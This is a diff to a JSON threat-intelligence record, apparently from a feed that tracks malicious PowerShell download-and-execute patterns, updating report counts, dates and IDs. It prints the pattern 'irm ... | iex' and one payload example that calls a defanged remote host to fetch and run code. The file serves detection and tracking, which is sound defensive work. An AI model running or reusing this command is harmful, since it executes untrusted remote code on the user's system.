@@ -453,9 +453,9 @@
   {
     "Pattern": "(irm '<URL>' -UserAgent 'WUA/<WUA_ID>' -Headers @{'X-WUA'='<WUA_ID>'})|iex",
     "DistinctPayloadCount": 3,
-    "ReportCount": 7,
+    "ReportCount": 8,
     "FirstSeen": "2026-11-24T18:20:46.379000+00:00",
-    "LastSeen": "2026-11-28T22:00:01.635000+00:00",
+    "LastSeen": "2026-11-29T22:24:00.070000+00:00",
     "ReportIds": [
       "cmwv0sxv609o70nml2djvoj24",
       "cmwv0uysm09pl0nml2qyjtgak",
@@ -463,7 +463,8 @@
       "cmwvvs4jb0ftx0nml55lbp5mi",
       "cmwwq0pjk06lv0oml745rpk3x",
       "cmwydoc7q0hn80omlhpmp4wd9",
-      "cmx0yeb7i03dc0omlo3oqffuo"
+      "cmx0yeb7i03dc0omlo3oqffuo",
+      "cmx2eozr80fsg0oml23nt8ndg"
     ],
     "PayloadExamples": [
       "(irm 'http://hagosuro[.]lc/dantestraff18/9956ca98593d95f4' -UserAgent 'WUA/bdda1e77b2' -Headers @{'X-WUA'='bdda1e77b2'})|iex",
